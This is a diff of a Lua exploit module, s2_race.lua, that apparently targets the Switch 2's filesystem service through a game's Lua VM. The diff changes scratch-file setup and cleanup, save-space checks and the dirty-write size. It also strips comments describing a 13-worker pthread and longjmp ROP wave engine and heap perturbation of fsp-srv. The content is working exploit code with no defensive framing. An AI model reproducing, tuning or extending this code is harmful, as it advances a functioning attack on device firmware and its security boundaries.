@@ -1,5 +1,4 @@
--- s2_race.lua — Scratch Setup, 13-Worker Pthread Wave Engine, Canary Campaign & Cache Alias
--- Target: Switch 2 (Ounce) — Seedsow Lullaby (Artemis Lua 5.1 VM)
+-- s2_race.lua
 
 local P  = require("s2_prim")
 local FS = require("s2_fs")
@@ -18,9 +17,6 @@ local str_rep    = string.rep
 local str_format = string.format
 local tbl_concat = table.concat
 
--- ---------------------------------------------------------------------------
--- 1. Configuration (Hybrid CivSwitchFS + Seedsow Hardware-Proven Parameters)
--- ---------------------------------------------------------------------------
 function M.create_config(attempt_idx)
     local base_buckets = {0x14A0000, 0x13B0000, 0x1450000, 0x1400000, 0x1360000}
     local start_idx = ((attempt_idx or 1) - 1) % #base_buckets + 1
@@ -36,7 +32,7 @@ function M.create_config(attempt_idx)
         SLOT_SIZE                  = 0x800,
         attemptIndex               = attempt_idx or 1,
         WAVE_READ_SIZE             = 0x180000,
-        DIRTY_FILE_SIZE            = 0x800000,  -- 8 MiB dirty write
+        DIRTY_FILE_SIZE            = 0x400000,
         MAX_CONTROL_WAVES          = 13,
         MAX_COPY_ATTEMPTS          = 20,
         COPY_BATCHES               = 1,
@@ -92,43 +88,34 @@ function M.log_attempt_summary(config, hit, elapsed_ms, log_fn)
         math_floor((elapsed_ms or 0) + 0.5)))
 end
 
--- ---------------------------------------------------------------------------
--- 2. Setup Steps (S1–S10): Sessions, Leftover Cleanup, Scratch Tree & Frames
--- ---------------------------------------------------------------------------
 function M.cleanup_leftover_scratch(fs, saved_handle, log_fn, scan_ns2_gap)
     local removed = {}
-    -- 0. Remove any s2_run.log from save:/ so root directory layout matches reference
     local log_entry = fs.ipc_get_entry_type(saved_handle, "/s2_run.log")
     if log_entry.transport == 0 and log_entry.result == 0 then
         fs.ipc_delete_file(saved_handle, "/s2_run.log")
         removed[#removed + 1] = "/s2_run.log"
     end
-    -- 1. Check /hole (single GetEntryType, zero directory allocation when absent)
     local hole_entry = fs.ipc_get_entry_type(saved_handle, "/hole")
     if hole_entry.transport == 0 and hole_entry.result == 0 then
-        fs.ipc_file_invalidate(saved_handle, "/hole/commit_data", 0x800000)
-        fs.ipc_file_invalidate(saved_handle, "/hole/big8", 0x800000)
+        fs.ipc_file_invalidate(saved_handle, "/hole/commit_data", 0x400000)
+        fs.ipc_file_invalidate(saved_handle, "/hole/big8", 0x400000)
         fs.remove_scratch_tree(saved_handle, "/hole")
         removed[#removed + 1] = "/hole"
     end
-    -- 2. Only list "/" for leftover /NS2_GAP_* when save space is low (commit 0b188bd:
-    -- opening IDirectory before the wave perturbs the fsp-srv heap)
     if scan_ns2_gap then
         local root_list = fs.ipc_list_directory(saved_handle, "/", 3)
         for _, entry in ipairs(root_list.entries or {}) do
             if entry.type == 0 and str_sub(entry.name, 1, 8) == "NS2_GAP_" then
                 local dir_path = "/" .. entry.name
-                fs.ipc_file_invalidate(saved_handle, dir_path .. "/commit_data", 0x1000000)
+                fs.ipc_file_invalidate(saved_handle, dir_path .. "/commit_data", 0x400000)
                 fs.remove_scratch_tree(saved_handle, dir_path)
                 removed[#removed + 1] = dir_path
             end
         end
     end
-    if #removed > 0 then
-        fs.ipc_commit(saved_handle)
-        if log_fn then
-            log_fn("SETUP: cleaned leftover scratch: " .. tbl_concat(removed, ", "))
-        end
+    fs.ipc_commit(saved_handle)
+    if #removed > 0 and log_fn then
+        log_fn("SETUP: cleaned leftover scratch: " .. tbl_concat(removed, ", "))
     end
     return removed
 end
@@ -190,14 +177,19 @@ function M.setup_attempt(rt, fs, config, log_fn)
         return {ok = false, failureReason = reason}
     end
 
+    local req_bytes = config.DIRTY_FILE_SIZE + 0x200000
     local space_before = fs.ipc_free_space(saved_handle, "/")
-    if space_before.error ~= 0 or space_before.bytes <= (config.DIRTY_FILE_SIZE + 0x410000) then
+    if space_before.error ~= 0 or space_before.bytes <= req_bytes then
         M.cleanup_leftover_scratch(fs, saved_handle, log_fn, true)
         space_before = fs.ipc_free_space(saved_handle, "/")
-        if space_before.error ~= 0 or space_before.bytes <= (config.DIRTY_FILE_SIZE + 0x410000) then
-            return fail_setup("insufficient-save-free-space", false)
+        if space_before.error ~= 0 or space_before.bytes <= req_bytes then
+            local diag = str_format("insufficient-save-free-space (free=0x%x, req=0x%x, ipc_err=0x%x)",
+                space_before.bytes or 0, req_bytes, space_before.error or 0)
+            log("SETUP FAIL: " .. diag)
+            return fail_setup(diag, false)
         end
     end
+    log(str_format("SETUP: save free space: 0x%x bytes (req: 0x%x)", space_before.bytes or 0, req_bytes))
 
     if fs.ipc_create_directory(saved_handle, SCRATCH_DIR) ~= 0 or fs.ipc_commit(saved_handle) ~= 0 then
         return fail_setup("scratch-root-create-failed", true)
@@ -431,9 +423,6 @@ function M.setup_attempt(rt, fs, config, log_fn)
     }
 end
 
--- ---------------------------------------------------------------------------
--- 3. 13-Worker Pthread + `longjmp` ROP Wave Infrastructure
--- ---------------------------------------------------------------------------
 function M.build_wave_infrastructure(rt, config, REQ, pin_pkt, clear_pkt, pre_pkt,
     save_clones, root_clones, storage_handle, root_session, trigger_buf, gates)
 
@@ -714,9 +703,6 @@ function M.execute_wave(rt, setup)
     }
 end
 
--- ---------------------------------------------------------------------------
--- 4. Payload & Profile Configuration, Wave Analysis, Campaign & Alias
--- ---------------------------------------------------------------------------
 require("s2_wave").attach(M)
 
 return M
